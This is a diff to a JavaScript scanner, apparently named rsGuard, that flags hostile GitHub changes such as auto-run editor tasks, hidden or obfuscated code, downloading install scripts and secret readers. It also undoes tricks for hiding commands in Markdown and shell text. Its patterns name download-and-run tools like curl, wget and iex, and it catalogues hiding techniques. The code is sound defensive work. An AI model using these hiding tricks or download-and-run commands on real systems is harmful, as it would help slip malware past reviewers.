@@ -26,6 +26,7 @@ const INSTALLERS = [
   'aspire.dev/install',
   'astral.sh',
   'atlasgo.sh',
+  'awscli.amazonaws.com',
   'azurecliprod.blob.core.windows.net',
   'biomejs.dev/install',
   'bootstrap.pypa.io/get-pip.py',
@@ -110,6 +111,7 @@ const INSTALLERS = [
   'github.com/saltstack/salt-bootstrap/',
   'github.com/stefanmaric/g/',
   'github.com/tursodatabase/turso/',
+  'go.dev/dl/*',
   'golangci-lint.run/install.sh',
   'goreleaser.com/static/run',
   'hermesagent.com/install',
@@ -157,6 +159,7 @@ const INSTALLERS = [
   'packages.gitlab.com/install/repositories/runner/',
   'packages.wazuh.com',
   'pdm-project.org/install',
+  'pdm-project.org/install-pdm.py',
   'php.new/install/',
   'pi.dev/install',
   'pixi.sh/install',
@@ -326,7 +329,7 @@ const RULES = [
   r('auto-run-task', 75, 'content', 'files', 'github', 'Adds an editor task that runs by itself when the folder is opened'),
   r('hidden-code', 60, 'content', 'files', 'github', 'Adds code far outside the visible part of a line, or inside a font or image file'),
   r('scrambled-code', 40, 'content', 'files', 'github', 'Adds code that was scrambled so nobody can read it'),
-  r('install-code', 40, 'content', 'files', 'github', 'Adds an install script to package.json that downloads something or holds code'),
+  r('install-code', 40, 'content', 'files', 'github', 'Adds a command that downloads something or holds code to the install scripts in package.json, the start of a dev container or the build of a Visual Studio project'),
   r('secret-reader', 40, 'content', 'files', 'github', 'Adds code that runs by itself and reads passwords and tokens, or runs something hidden'),
   r('weaker-workflow', 40, 'content', 'files', 'github', 'Outsider takes a protection out of a workflow'),
   r('check-by-hand', 40, 'content', 'files', 'precaution', 'Changes a workflow or an editor task file in a way that rsGuard cannot judge'),
@@ -368,7 +371,9 @@ const HTML_BLOCK = /^<\/?(?:address|article|aside|base|basefont|blockquote|body|
 const DECLARED = [[/^<\?/, '?>'], [/^<!\[CDATA\[/, ']]>'], [/^<![a-z]/i, '>']];
 const declared = (text) => DECLARED.find(([re]) => re.test(text))?.[1];
 const MARKER = /^(?:[-*+]|(\d{1,9})[.)])(?=[ \t]|$)/;
-const RULER = /^(?:(?:\*[ \t]*){3,}|(?:-[ \t]*){3,}|(?:_[ \t]*){3,}|=+[ \t]*)$/;
+const RULER = /^(?:(?:\*[ \t]*){3,}|(?:-[ \t]*){3,}|(?:_[ \t]*){3,})$/;
+const NOTE = /^\[\^[^\]\s]+\]:[ \t]*/; // a footnote, which holds other blocks like a list item
+const DEFINITION = /^\s*\[(?:[^\[\]\\]|\\[\s\S]){1,999}\]:/; // [a]: <x>, of which nothing is seen
 const BLOCK_START = /^(?:`{3,}[^`]*$|~{3,}|#{1,6}(?:[ \t]|$)|>|<!--|<\?|<![a-z]|<!\[CDATA\[)/i;
 const UNDERLINE = /^(?:=+|-+)[ \t]*$/;
 const TABLE_LINE = /^\|?[ \t]*:?-+:?[ \t]*(?:\|[ \t]*:?-+:?[ \t]*)*\|?[ \t]*$/;
@@ -382,11 +387,16 @@ function indent(line, at, column) {
   return { at: i, width: col - column };
 }
 
-function splitComments(body) {
-  const source = body.replace(/\r\n?/g, '\n');
-  if (!source.includes('<!--')) return { shown: source, comments: [] };
+/** Stands behind the ``` of a real code block, until settleFences in normalize.js has read it. No keyboard has it. */
+const FENCE = '\ue0fe';
+const MAY_FENCE = /^[ \t>]*(?:(?:[-*+]|\d{1,9}[.)]|\[\^[^\]\s]+\]:)[ \t]+){0,20}(?:`{3}|~{3})/m;
+
+/** @param marked also write down where a code block starts and ends, since the rules look for it with less care than GitHub */
+function splitComments(body, marked = false) {
+  const source = (marked ? body.replaceAll(FENCE, '') : body).replace(/\r\n?/g, '\n');
+  if (!source.includes('<!--') && !(marked && MAY_FENCE.test(source))) return { shown: source, comments: [] };
   const comments = [];
-  const cuts = [];
+  const cuts = []; // from, to, and what comes in its place
   let open = -1; // where a comment started that has no end yet
   let fence = null;
   let doubt = false;
@@ -398,6 +408,7 @@ function splitComments(body) {
   let depth = 0;
   let outlived = false;
   let mixed = false;
+  let noted = 0; // how many list items are open in the outermost footnote, itself included
   let pieces = []; // the lines of the paragraph, without > and spaces in front
 
   const cut = (from, to, inside) => { cuts.push([from, to]); comments.push(inside); };
@@ -448,7 +459,12 @@ function splitComments(body) {
   /** Text of a paragraph, a heading or a table cell. */
   function inline(parts) {
     const text = parts.map(([a, b]) => source.slice(a, b)).join('\n');
-    if (!text.includes('<!--')) return;
+    if (!/<!--|<!\[CDATA\[|<\?|<![a-z]/i.test(text)) return;
+    if ((doubt || DEFINITION.test(text)) && text.includes('<!--')) { // where it ends is hard to tell, so all of it is shown
+      for (const m of text.matchAll(/<!--([\s\S]*?)-->/g)) comments.push(m[1]);
+      doubt = true;
+      return;
+    }
     const starts = [];
     let sum = 0;
     for (const [a, b] of parts) { starts.push(sum); sum += b - a + 1; }
@@ -479,6 +495,8 @@ function splitComments(body) {
         const inside = text.slice(i + 4, end);
         // <!-- a ---> is no comment in the middle of a sentence, and after a <? without an end GitHub reads <!-- in its own way
         odd ||= !!missing.size || /-$|<!|--!>/.test(inside);
+        // a tag behind it may swallow what comes next
+        doubt ||= odd && /<[a-z]/i.test(text.slice(i + 4));
         if (odd) comments.push(inside);
         else cut(place(i), place(end + 2) + 1, inside);
         i = end + 3;
@@ -486,11 +504,16 @@ function splitComments(body) {
         const until = declared(text.slice(i, i + 9));
         const end = until && !missing.has(until) ? text.indexOf(until, i + 2) : -1;
         if (until && end < 0) missing.add(until);
+        // to a browser it ends at the first >
+        if (end >= 0 && /<[a-z]/i.test(text.slice(i + 2, end))) odd = doubt = true;
         i = end < 0 ? i + (tagAt(text, i) || 1) : end + until.length;
       }
     }
   }
   const endsHtml = (line) => (/^\w/.test(html) ? RAW_END.test(line) : line.includes(html));
+  const put = (at, text) => { if (marked) cuts.push([at, at, text]); };
+  /** The quote or list item around a code block is over, and so is the block. It gets a last line that says so. */
+  const leave = (at) => { if (fence) put(at, `${fence.empty ? '\n' : ''}${fence.quote}${fence.mark}${FENCE}\n`); fence = null; };
   const flush = () => { if (pieces.length) inline(pieces); pieces = []; };
   const cells = (from, to) => {
     let start = from;
@@ -507,9 +530,16 @@ function splitComments(body) {
     const begin = start;
     start = stop + 1;
 
+    // GitHub moves a footnote to the end of the page, with a comment that is still open in it
+    if (open >= 0 && line && ((noted && lists.length >= noted && ((line.match(/^[\s>]*/)[0].match(/>/g) ?? []).length < depth || indent(line, 0, 0).width < lists[noted - 1])) || NOTE.test(line.replace(/^[\s>]+/, '')))) {
+      cut(open, begin, source.slice(open + 4, begin));
+      open = -1;
+      doubt = true;
+    }
     // A tag in raw HTML that never ends, a comment that ends with --!>, or one that ends inside another. What a browser makes of the rest is anybody's guess, so show all of it.
     if (doubt || (inTag && !html && open < 0)) {
       for (const m of source.slice(begin).matchAll(/<!--([\s\S]*?)(?:-->|$)/g)) comments.push(m[1]);
+      open = -1;
       break;
     }
     if (open >= 0) {
@@ -539,15 +569,16 @@ function splitComments(body) {
       quotes++;
       column += space.width + 1;
       at = space.at + 1;
-      if (line[at] === ' ' || line[at] === '\t') { at++; column++; }
+      if (line[at] === ' ') { at++; column++; }
       space = indent(line, at, column);
+      if (line[at] === '\t') { space.width--; column++; } // one column of the tab belongs to the >
     }
     const blank = space.at >= line.length;
     let lazy = false; // text that goes on with the paragraph of a quote or list without its > or spaces
     if (quotes !== depth) {
       // a paragraph may go on without its >
       lazy = quotes < depth && !!pieces.length && !blank && !startsBlock();
-      if (!lazy) { flush(); lists = []; fence = null; html = null; table = false; depth = quotes; }
+      if (!lazy) { flush(); lists = []; leave(begin); html = null; table = false; depth = quotes; }
     }
     let popped = false;
     let base = lists.length ? lists[lists.length - 1] : 0;
@@ -557,7 +588,7 @@ function splitComments(body) {
         if (lazy) break;
         lists.pop();
         popped = true;
-        if (fence && fence.base > (lists[lists.length - 1] ?? 0)) fence = null;
+        if (fence && fence.base > (lists[lists.length - 1] ?? 0)) leave(begin);
         if (html) html = null;
         table = false;
         base = lists[lists.length - 1] ?? 0;
@@ -566,13 +597,17 @@ function splitComments(body) {
     function offset() { return quotes ? at && column : 0; }
     function startsBlock() {
       const rest = line.slice(space.at);
-      return space.width < 4 && (MARKER.test(rest) || RULER.test(rest) || BLOCK_START.test(rest) || HTML_BLOCK.test(rest) || RAW_BLOCK.test(rest) || onlyTag(rest));
+      return space.width < 4 && (NOTE.test(rest) || MARKER.test(rest) || RULER.test(rest) || BLOCK_START.test(rest) || HTML_BLOCK.test(rest) || RAW_BLOCK.test(rest) || onlyTag(rest));
     }
     let left = column + space.width - offset() - base;
 
     if (fence) {
       const end = /^(`{3,}|~{3,})[ \t]*$/.exec(line.slice(space.at));
-      if (end && left <= 3 && end[1][0] === fence.mark[0] && end[1].length >= fence.mark.length) fence = null;
+      if (end && left <= 3 && end[1][0] === fence.mark[0] && end[1].length >= fence.mark.length) {
+        if (fence.empty) put(begin, '\n');
+        put(begin + space.at + end[1].length, FENCE);
+        fence = null;
+      } else fence.empty = false;
       continue;
     }
     if (html) {
@@ -587,6 +622,8 @@ function splitComments(body) {
       flush();
       table = false;
       if (emptyItem) lists.pop();
+      // a line of spaces ends a footnote, an empty one does not
+      if (noted && lists.length >= noted && line && space.width < 4) lists.length = noted - 1;
       emptyItem = false;
       continue;
     }
@@ -597,10 +634,22 @@ function splitComments(body) {
     // new list items, also several on one line
     for (;;) {
       const rest = line.slice(space.at);
+      const note = left <= 3 && lists.length < 50 ? NOTE.exec(rest)?.[0].length : 0;
+      if (note) {
+        flush();
+        table = false;
+        if (!noted || lists.length < noted) noted = lists.length + 1;
+        lists.push((lists[lists.length - 1] ?? 0) + 4);
+        column += space.width + note;
+        space = { at: space.at + note, width: 0 };
+        left = 0;
+        emptyItem = !line.slice(space.at).trim();
+        continue;
+      }
       const item = left <= 3 && lists.length < 50 && !RULER.test(rest) ? MARKER.exec(rest) : null;
       if (!item) break;
-      const empty = rest.length === item[0].length || !rest.slice(item[0].length).trim();
-      if (pieces.length && !popped && (empty || (item[1] !== undefined && Number(item[1]) !== 1))) break;
+      const empty = !rest.slice(item[0].length).replace(/^[ \t]+\[[ x]\](?=[ \t]+$)/i, '').trim();
+      if (pieces.length && !popped && (!rest.slice(item[0].length).trim() || (item[1] !== undefined && Number(item[1]) !== 1))) break;
       flush();
       table = false;
       const from = column + space.width + item[0].length;
@@ -615,7 +664,7 @@ function splitComments(body) {
     }
     const rest = line.slice(space.at);
     const from = begin + space.at;
-    if (!rest) continue;
+    if (!rest || emptyItem) continue;
     if (left >= 4) {
       // code, unless it goes on with a paragraph
       if (pieces.length) pieces.push([from, stop]);
@@ -624,15 +673,24 @@ function splitComments(body) {
     }
     if (rest[0] === '>') { // a quote inside a list item
       flush();
-      const inner = /^(?:>[ \t]{0,4})+/.exec(rest)[0].length;
-      if (/^(?:`{3,}|~{3,}|[-*+\d<])/.test(rest.slice(inner))) continue;
-      if (rest.slice(inner).trim()) pieces.push([from + inner, stop]);
+      const inner = /^>[ \t]{0,4}(?:(?:>|(?:[-*+]|\d{1,9}[.)])(?=[ \t]|$))[ \t]{0,4})*/.exec(rest)[0].length;
+      if (/^(?:`{3,}|~{3,}|<)/.test(rest.slice(inner))) continue;
+      if (/^#{1,6}(?:[ \t]|$)/.test(rest.slice(inner))) inline([[from + inner, stop]]);
+      else if (rest.slice(inner).trim() && !RULER.test(rest.slice(inner))) pieces.push([from + inner, stop]);
       continue;
     }
     const mark = /^(`{3,}(?![^\n]*`)|~{3,})/.exec(rest)?.[1];
-    if (mark) { flush(); table = false; fence = { mark, base: lists[lists.length - 1] ?? 0 }; continue; }
+    if (mark) { flush(); table = false; 
+      const quote = '> '.repeat(quotes);
+      fence = { mark, base: lists[lists.length - 1] ?? 0, quote, empty: true };
+      // behind the - of a list it gets a line of its own
+      if (/[^ \t>]/.test(line.slice(0, space.at))) put(from, `\n${quote}`);
+      put(from + mark.length, FENCE);
+      continue;
+    }
     if (rest.startsWith('<!--')) {
       flush();
+      if (doubt) { start = begin; continue; }
       table = false;
       raw(from, stop);
       // the block ends with the first --> on this line, a second comment may run on
@@ -640,8 +698,10 @@ function splitComments(body) {
       continue;
     }
     const until = declared(rest);
+    if (/^<![a-z]/.test(rest)) { doubt = true; start = begin; continue; } // GitHub takes capitals only, other programs these too
     if (until) {
       flush();
+      if (doubt) { start = begin; continue; }
       table = false;
       raw(from, stop);
       html = rest.includes(until) ? null : until;
@@ -651,6 +711,7 @@ function splitComments(body) {
     const tag = RAW_BLOCK.exec(rest)?.[1] ?? (HTML_BLOCK.test(rest) || ((!pieces.length || popped) && onlyTag(rest)) ? 'blank' : null);
     if (tag) {
       flush();
+      if (doubt) { start = begin; continue; }
       table = false;
       raw(from, stop);
       html = tag !== 'blank' && RAW_END.test(rest) ? null : tag;
@@ -672,13 +733,14 @@ function splitComments(body) {
     pieces.push([from, stop]);
   }
   flush();
-  if (open >= 0) cut(open, source.length, source.slice(open + 4));
+  if (open >= 0 && !doubt) cut(open, source.length, source.slice(open + 4));
 
   cuts.sort((a, b) => a[0] - b[0]);
   let shown = '';
   let done = 0;
-  for (const [from, to] of cuts) {
+  for (const [from, to, text = ''] of cuts) {
     if (from > done) shown += source.slice(done, from);
+    if (from >= done) shown += text;
     done = Math.max(done, to);
   }
   return { shown: shown + source.slice(done), comments };
@@ -699,8 +761,31 @@ function closingRun(text, from, n) {
 
 // Undoes the usual tricks for hiding a command. Works on text only, nothing is run.
 
+
 const INVISIBLE = /[\0-\x08\x0E-\x1F\x7F-\x84\x86-\x9F\u00AD\u034F\u061C\u115F\u1160\u17B4\u17B5\u180B-\u180F\u200B-\u200F\u202A-\u202E\u2060-\u206F\u3164\uFE00-\uFE0F\uFEFF\uFFA0\uFFF9-\uFFFB]|[\u{1D173}-\u{1D17A}\u{E0000}-\u{E01EF}]/gu;
 const FOLD_LIMIT = 16_000;
+const MOST_NAMES = 5000; // variables in one text. With a low number, harmless ones in front would switch this off.
+
+/** What was put into a variable, in the order of the text. A value that comes later says nothing about a command above it. */
+class Values {
+  constructor() { this.names = new Map(); this.size = 0; }
+  set(name, at, value) {
+    if (this.size >= MOST_NAMES) return;
+    this.size++;
+    if (!this.names.has(name)) this.names.set(name, []);
+    this.names.get(name).push([at, value]);
+  }
+  /** The last value above this place, or the first one, for a function that is called further down. */
+  get(name, at) {
+    const all = this.names.get(name);
+    if (!all) return undefined;
+    let [low, high] = [0, all.length];
+    while (low < high) { const mid = (low + high) >> 1; if (all[mid][0] < at) low = mid + 1; else high = mid; }
+    return all[Math.max(0, low - 1)][1];
+  }
+  has(name) { return this.names.has(name); }
+  delete(name) { this.names.delete(name); }
+}
 
 // Cyrillic and Greek letters that look Latin
 const LOOKALIKE = new Map(Object.entries({
@@ -709,10 +794,12 @@ const LOOKALIKE = new Map(Object.entries({
   К: 'K', М: 'M', О: 'O', Р: 'P', Ѕ: 'S', Т: 'T', Х: 'X', У: 'Y', α: 'a', ε: 'e', ι: 'i', κ: 'k', ν: 'v', ο: 'o', ρ: 'p',
   τ: 't', υ: 'u', χ: 'x', Α: 'A', Β: 'B', Ε: 'E', Η: 'H', Ι: 'I', Κ: 'K', Μ: 'M', Ν: 'N', Ο: 'O', Ρ: 'P', Τ: 'T', Χ: 'X', ɡ: 'g', ı: 'i',
 }));
+const OTHER_ALPHABET = /[\u0261\u0131\u0370-\u052F]/;
 const MIXED_WORD = /[A-Za-z\u0370-\u03FF\u0400-\u052F\u0261\u0131]{2,60}/g;
 
 /** Only touches words that mix alphabets, so normal Russian or Greek stays as it is. */
 function foldLookalikes(text) {
+  if (!OTHER_ALPHABET.test(text)) return text;
   return text.replace(MIXED_WORD, (w) => {
     if (!/[A-Za-z]/.test(w) || !/[^A-Za-z]/.test(w)) return w;
     const out = [...w].map((c) => LOOKALIKE.get(c) ?? c).join('');
@@ -771,10 +858,76 @@ function decoded(text) {
   return out === text ? text : out.split(/(@[\u200b-\u200d\u2060])/).map((part, i) => (i % 2 ? part : clean(part))).join('');
 }
 
+/** A line that begins with ``` and starts no code block, without these signs. */
+function unfenced(line) {
+  const [, before, code] = /^([ \t>]*)(?:`{3,}(?!`)([^`]+)(?=`{3}))?/.exec(line);
+  if (code) return `${before}\`${code}\`${line.slice(line.indexOf(code) + code.length).replace(/^`+/, '')}`;
+  return before + line.slice(before.length).replace(/^(?:(?:`{3,}|~{3,})[ \t>]*)+/, '');
+}
+const STARTS_FENCE = /^[ \t>]*(?:`{3,}|~{3,})[^\n]*/gm;
+/** Leaves only the ``` that start or end a code block on GitHub, in the way that CODE and withoutFences look for them. */
+const settleFences = (text) => text.replace(STARTS_FENCE, (line) => {
+  const [, before, mark, real, rest] = /^([ \t>]*)(`{3,}|~{3,})(\ue0fe?)(.*)$/s.exec(line);
+  return real ? `${before.length < 13 ? before : before.includes('>') ? '>' : ''}${mark}${rest.slice(0, 100)}` : unfenced(line);
+}).replaceAll(FENCE, '');
+
+/** The text around the code blocks, and around ```code``` in a line. */
+const withoutFences = (text) => text.replace(/(^|\n)[ \t>]{0,12}(`{3,}|~{3,})[^\n]{0,200}\n[\s\S]*?(?:\n[ \t>]{0,12}\2|$)/g, '$1 ')
+  .replace(/(?<!`)(`{3,})(?!`)[^\n]{1,2000}?(?<!`)\1(?!`)/g, ' ');
+
 // a code block or `code`, with two groups, so split() gives text, code and fence in turns
-const CODE = /((?:^|\n)[ \t>]{0,12}(`{3,}|~{3,})[^\n]{0,200}\n[\s\S]*?(?:\n[ \t>]{0,12}\2|$)|(?<!`)`[^`\n]{1,2000}`(?!`))/;
+const CODE = /((?:^|\n)[ \t>]{0,12}(`{3,}|~{3,})[^\n]{0,200}\n[\s\S]*?(?:\n[ \t>]{0,12}\2|$)|(?<![`\\])`[^`\n]{1,2000}`(?!`))/;
+/** Changes only what stands in no code. */
+const outsideCode = (text, change) => text.split(CODE).map((part, i) => (i % 3 === 0 ? change(part) : i % 3 === 1 ? part : '')).join('');
 const TAG = /<\/?[a-z][a-z0-9]{0,15}(?:\s(?:[^<>"']|"[^"<]{0,300}"|'[^'<]{0,300}'){0,500})?\/?>/gi;
+// the same by the book, with an attribute of any length and a > or < in it
+const WHOLE_TAG = /<[a-z][a-z0-9-]*(?:\s+[a-z_:][\w.:-]*(?:\s*=\s*(?:"[^"]*"|'[^']*'|[^\s"'=<>`]+))?)+\s*\/?>/gi;
 const LINE_TAG = /^<\/?(?:blockquote|br|caption|center|dd|details|div|dl|dt|figcaption|figure|h[1-6]|hr|li|ol|p|pre|summary|table|tr|ul)\b/i;
+
+/**
+ * A command that goes on in the next line, with all the spaces in front of it, as one line. `run: |` in YAML is something else.
+ * Behind a |, a $( and an iex ( the shell takes empty lines and remarks as well.
+ */
+const oneLine = (text) => text.replace(/(?<!:[ \t]{0,3})\|[ \t]*(?:[`\\^]|#[^\n]*)?\n(?:[ \t]*(?:#[^\n]*|[`\\])?\n)*[ \t]*(?:>[ \t]{1,3})?(?=\S)/g, '| ')
+  .replace(/([<$]\(|\b(?:iex|invoke-expression)[ \t]{0,3}\()[ \t]*(?:#[^\n]*|\\)?\n(?:[ \t]*(?:#[^\n]*|\\)?\n)*[ \t]*/gi, '$1\n')
+  .replace(/[ \t][`\\^]\n(?:[ \t]*[`\\^]\n)*[ \t]*/g, ' ').replace(/(?<=\|)[ \t]{4,}/g, ' ');
+
+/** Four spaces between two words mean the same as one, also to a shell, and most patterns look for up to three. */
+const narrow = (text) => text.replace(/(?<=\S)[ \t]{4,}(?=\S)/g, ' ');
+
+const LONG = 100; // most patterns look over this much of a harmless text, and none of them over any length
+const shortName = (name) => (name.length > LONG ? name.slice(0, 25) + name.slice(-25) : name);
+/** A long word without its middle. The name of a file at its end stays the same wherever it stands. */
+function shortWord(word) {
+  const cut = Math.max(word.lastIndexOf('/'), word.lastIndexOf('\\')) + 1;
+  return (cut > 60 ? `${word.slice(0, 60).replace(/[/\\]+$/, '')}${word[cut - 1]}` : word.slice(0, cut)) + shortName(word.slice(cut));
+}
+const LONG_CALL = /\b(?:curl|wget)(?:\.exe)?[ \t](?:[^\n|;&"'\\`()]|\\[^\n]|"(?:[^"\\\n]|\\[^\n])*"|'[^'\n]*')+/gi;
+/** A long call of curl with nothing but its addresses and the file that it saves. */
+function shortCall(call) {
+  if (call.length < 300) return call;
+  const words = call.match(/(?:[^\s"'\\]|\\[^\n]|"(?:[^"\\\n]|\\[^\n])*"|'[^'\n]*')+/g);
+  const kept = words.filter((x, i) => i && (/^["']?https?:\/\//i.test(x) || /^(?:-\w{0,8}[oOdFTxK]\S*|--(?:output|data|form|upload-file|json|post|body|p\w{0,8}prox|pre|res|connect-to|sock|conf|doh|dns|int|un|abs)\S*|--remote-name|\d?>.*)$/s.test(x) || /^(?:-\w{0,8}[oOdFTxK]|--(?:output(?:-document)?|data[\w-]*|form|upload-file|json|[\w-]*prox\w*|res\w*|connect-to|sock[\w-]*|conf\w*|doh-url|dns-[\w-]+|int\w*|unix-[\w-]+|abs[\w-]+)|\d?>{1,2})$/.test(words[i - 1])));
+  if (!kept.some((x) => /^["']?https?:/i.test(x))) kept.push(words.findLast((x, i) => i && x[0] !== '-' && /\w[.:][\w[]/.test(x) && !/^-\w?[HAbedo]$/.test(words[i - 1])) ?? words.at(-1));
+  return `${words[0]} ${[...new Set(kept)].filter((x, i, all) => i < 6 || i > all.length - 7).join(' ')} `;
+}
+/**
+ * A command without the length of its parts: a signed address, a header, one option many times. A shell takes words of any
+ * length, and curl <700 letters> | sh is still a download that runs. For finding a command only, because the addresses are no longer whole.
+ * `whole` gets what they were.
+ */
+function brief(text, whole = new Map()) {
+  if (!/[^\s"'<>|;&()`$]{100}|(["'])[^\n"']{100,}\1|(?:\s-{1,2}[\w-]{1,30}){8}|(?:\s-\w{1,3}\s{1,3}(?:"[^"\n]*"|'[^'\n]*')){4}|@\{[^}\n]{100}|\b(?:curl|wget)\b[^\n]{300}/i.test(text)) return text;
+  return text
+    // the page of a header says nothing about what is run
+    .replace(/\s(?:-H|--header|-A|--user-agent|-b|--cookie|--referer|-headers|-useragent)[ \t=:]{1,3}(?:"(?:[^"\\\n$`]|\\[^\n])*"|'[^'\n]*'|@\{[^{}\n$]*\})(?=\s)/gi, ' ')
+    .replace(/(["'])(?=[^\s"']{0,200}\s)[^\n"'$`|;<>(){}]{100,}\1/g, (all, quote) => (/:\/\//.test(all) ? all : `${quote}${all.slice(1, 9).trim()}${quote}`))
+    .replace(/(["'])https?:\/\/[^\s"'<>|()`$]{100,}\1/gi, (all, quote) => all.slice(0, -1).replace(/[?#].*$/s, '?q') + quote)
+    .replace(/https?:\/\/[^\s"'<>|;&()`$]{60,}/gi, (all) => { const x = shortWord(all.replace(/(?<=^https?:\/\/)[^/?#@]{60,}@/, 'a@').replace(/[?#].{60,}$/, '?q')); if (x !== all) whole.set(x, all); return x; })
+    .replace(/[^\s"'<>|;&()`$=]{100,}/g, shortWord)
+    .replace(/(?:\s-{1,2}[\w-]{1,30}(?=\s)){8,}/g, (all) => { const [last, ...rest] = all.trim().split(/\s+/).reverse(); return ` ${[...new Set(rest)].filter((x) => /^-\w*[oO]$|^--output|^-(?:e\w*|w\w*)$/.test(x)).slice(0, 4).join(' ')} ${last}`; })
+    .replace(/(\s{1,3}[-/][\w-]{1,30})\1{3,}(?=\s)/g, '$1').replace(LONG_CALL, shortCall);
+}
 
 /** PowerShell takes the quotes and dashes of a word processor for the ones on the keyboard. */
 const plainSigns = (text) => text.replace(/[‘’‚‛]/g, "'").replace(/[“”„]/g, '"').replace(/(?<=\s)[–—―](?=[a-z])/gi, '-');
@@ -785,16 +938,124 @@ function withoutTags(text) {
   return text.split(CODE)
     .map((part, i) => (i % 3 === 0 ? part
       // a <pre> is a code block, so keep its lines together. Stop at the next one, or many open ones take forever.
-      .replace(/<pre(?:\s[^<>]{0,500})?>((?:(?!<pre[\s>])[\s\S]){0,20000}?)<\/pre>/gi, (_, code) => `\n~~~\n${code}\n~~~\n`)
+      .replace(/<pre(?:\s[^<>]*)?>((?:(?!<pre[\s>])[\s\S]){0,20000}?)<\/pre>/gi, (_, code) => `\n~~~\n${code.replace(STARTS_FENCE, unfenced)}\n~~~\n`)
+      .replace(WHOLE_TAG, (tag) => (tag.length < 300 && !/[<>]/.test(tag.slice(1, -1)) ? tag : LINE_TAG.test(tag) ? '\n' : ''))
       .replace(TAG, (tag) => (LINE_TAG.test(tag) ? '\n' : '')) : i % 3 === 1 ? part : '')).join('');
 }
 
-/** i**r**m and https\://... look like a plain command on the page. */
+/** i**r**m, **irm** and https\://... look like a plain command on the page. */
 function withoutMarks(text) {
-  if (!/\\[!-/:-@[-`{-~]|\w[*~]{1,3}\S|\S[*~]{1,3}\w/.test(text)) return text;
+  if (!/\\[!-/:-@[-`{-~]|[*~]\S|(?<!\w)_{1,3}[^\s_]/.test(text)) return text;
   return text.split(CODE).map((part, i) => (i % 3 === 0 ? part
-    .replace(/(?<=\w)(\*{1,3}|~{1,2})(?![\s*~])([^*~\n]{1,200})(?<!\s)\1|(\*{1,3}|~{1,2})(?![\s*~])([^*~\n]{1,200})(?<!\s)\3(?=\w)/g, (_, _a, x, _b, y) => x ?? y)
+    .replace(/(\*{1,3}|~{1,2})(?![\s*~])([^*~\n]{1,200})(?<!\s)\1/g, '$2')
+    // a_b_c keeps its lines, and so does an address
+    .replace(/https?:\/\/[^\s<>"'`]{1,4000}|(?<![\p{L}\p{N}_])(_{1,3})(?![\s_])([^_\n]{1,200})(?<!\s)\1(?![\p{L}\p{N}_])/gu, (all, mark, x) => (mark ? x : all))
+    .replace(/\\([!-/:-@[-`{-~])/g, '$1').replace(STARTS_FENCE, unfenced) : i % 3 === 1 ? part : '')).join('');
+}
+
+// what cmd takes in front of a command without a word: , ; = ^ @ ( and "", another place for the output, call, an if, and one more cmd /c
+const CMD_SKIPS = /(^|[\n&|])((?:[ \t,;=^@(]{1,200}|\d?[<>]{1,2}[ \t]{0,3}(?:&\d|[\w.%\\-]{1,60})[ \t]|""|call[ \t]|if[ \t]{1,3}(?:\/i[ \t]{1,3})?(?:not[ \t]{1,3})?[^\s=]{1,40}==[^\s=]{1,40}[ \t]|"?(?:cmd(?:\.exe)?|%comspec%)"?(?:[ \t]{0,3}\/[a-z](?::\w{1,8})?){0,4}[ \t]{0,3}\/[cr][ \t]{0,3}"?){1,20})/gi;
+function asCmd(text) {
+  if (!/\bcmd\b|%comspec%|\.(?:bat|cmd|exe|ps1|vbs|js|hta|msi)\b|powershell|pwsh/i.test(text)) return text;
+  // (fix.exe) on a line of its own names a file
+  return text.replace(CMD_SKIPS, (all, sign, skipped) => (/^[\s(]*$/.test(skipped) && (skipped.trim() === '' || !/[&|]/.test(sign)) ? all : `${sign} `));
+}
+
+// and a shell: ! ( {, another place for the output, A=1, a variable that is empty, if and for, nice and time. A > with a space behind it can be a quote.
+const SH_SKIPS = new RegExp(`(^|[\\n&|;])((?:${[
+  '[ \\t]{1,200}', '[({!](?=[ \\t(\\w./$])', '""|\'\'', '\\$(?:\\w{1,20}|\\{\\w{1,20}\\})[ \\t](?=[\\w./])', '(?:\\$\\([ \\t]{0,3}(?::|true)[ \\t]{0,3}\\)|`(?::|true)`)',
+  '(?:&|\\d)?[<>]{1,3}[|&]?(?:[ \\t]{0,3}/dev/\\w{1,20}|[^\\s<>|;&()]{1,60})[ \\t]', '[A-Za-z_]\\w{0,30}=(?:"[^"\\n]{0,120}"|\'[^\'\\n]{0,120}\'|[^\\s;&|()<>"\'`]{0,120})[ \\t]',
+  '(?:if|while|until)[ \\t](?![^;|\\n]{0,40}(?:sh|python|perl|ruby|node|osascript|curl|wget|nc|\\./))[^;|\\n]{1,40};\\s{0,3}(?:then|do)\\b', 'for[ \\t]{1,3}\\w{1,20}[ \\t]{1,3}in[ \\t][^;|\\n]{0,60};\\s{0,3}do\\b', 'case[ \\t]{1,3}[^\\s;|]{1,40}[ \\t]{1,3}in[ \\t]{1,3}[^)\\n;|]{1,30}\\)', '(?::|true)[ \\t]{0,3};',
+  '(?:if|while|until|then|do|else|elif|coproc|eval|builtin|(?:sudo|nice|ionice|timeout|stdbuf|nohup|setsid|exec|command|time|env)(?:[ \\t]{1,3}(?:-{1,2}[\\w-]{1,20}|\\d{1,5}[smhd]?)){0,4})[ \\t]',
+].join('|')}){1,20})(?!\\w{1,20}=)`, 'g');
+const asShell = (text) => (/\b(?:ba|z|da|k|a)?sh\b|python|perl|ruby|node|osascript|chmod|<\(/.test(text) ? bareShell(text) : text);
+function bareShell(text) {
+  return text.replace(SH_SKIPS, (all, sign, skipped) => (skipped.trim() ? `${sign} ` : all));
+}
+
+// > [!TIP] in the first line of a quote that is not empty makes a coloured box of it, also with a \ or an entity in it or a <br> behind it
+const ALERT = /^\s*\[!(?:note|tip|important|warning|caution)\]\s*$/i;
+const isAlert = (line) => ALERT.test(line) || (/[\\&<]/.test(line) && ALERT.test(decodeEntities(line).replace(TAG, '').replace(/\\(?=[[\]!])/g, '')));
+/** The author's own words stand in such a box, and nobody is quoted. */
+function openAlerts(text) {
+  if (!/^ {0,3}>[^\n]{0,60}(?:note|tip|important|warning|caution|&#)/im.test(text)) return text;
+  let state = ''; // '' for no quote, 'box', or 'quote'
+  return text.split('\n').map((line) => {
+    const marked = /^ {0,3}>/.test(line);
+    if (!marked) {
+      if (!line.trim()) state = '';
+      return line;
+    }
+    const inside = line.replace(/^ {0,3}>[ \t]?/, '');
+    if (!state && inside.trim()) {
+      state = isAlert(inside) ? 'box' : 'quote';
+      if (state === 'box') return '';
+    }
+    return state === 'box' ? inside : line;
+  }).join('\n');
+}
+
+/** The words of a sentence as the page shows them: it **works** now, f<b></b>ixed, [it helped](https://...) */
+function asShown(text) {
